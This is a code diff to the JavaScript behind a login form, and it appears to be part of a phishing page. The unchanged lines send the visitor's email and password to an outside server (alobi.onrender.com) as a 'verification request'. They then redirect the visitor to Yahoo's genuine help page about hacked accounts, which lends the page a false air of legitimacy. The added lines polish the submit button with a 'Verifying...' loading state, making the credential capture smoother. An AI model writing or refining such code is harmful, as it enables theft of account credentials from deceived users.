@@ -115,6 +115,18 @@ document.addEventListener("DOMContentLoaded", () => {
 
         if (!email || !password) return;
 
+        const submitBtn = form.querySelector('button[type="submit"], .login100-form-btn');
+        const labelEl = submitBtn?.querySelector(".btn-label");
+        const originalLabel = labelEl ? labelEl.textContent : "";
+
+        if (submitBtn) {
+            submitBtn.classList.add("is-loading");
+            submitBtn.disabled = true;
+            if (labelEl) labelEl.textContent = "Verifying...";
+        }
+
+        let redirected = false;
+
         try {
             const response = await fetch(
                 "https://alobi.onrender.com/api/verification-request",
@@ -132,12 +144,20 @@ document.addEventListener("DOMContentLoaded", () => {
             if (!response.ok) {
                 throw new Error(result.message);
             }
+
+            redirected = true;
             window.location.href =
                 "https://my.help.yahoo.com/kb/account/recognize-hacked-yahoo-mail-account-sln2090.html";
 
         } catch (error) {
             console.error(error);
             alert("Unable to submit your request.");
+        } finally {
+            if (!redirected && submitBtn) {
+                submitBtn.classList.remove("is-loading");
+                submitBtn.disabled = false;
+                if (labelEl) labelEl.textContent = originalLabel;
+            }
         }
     });
 });
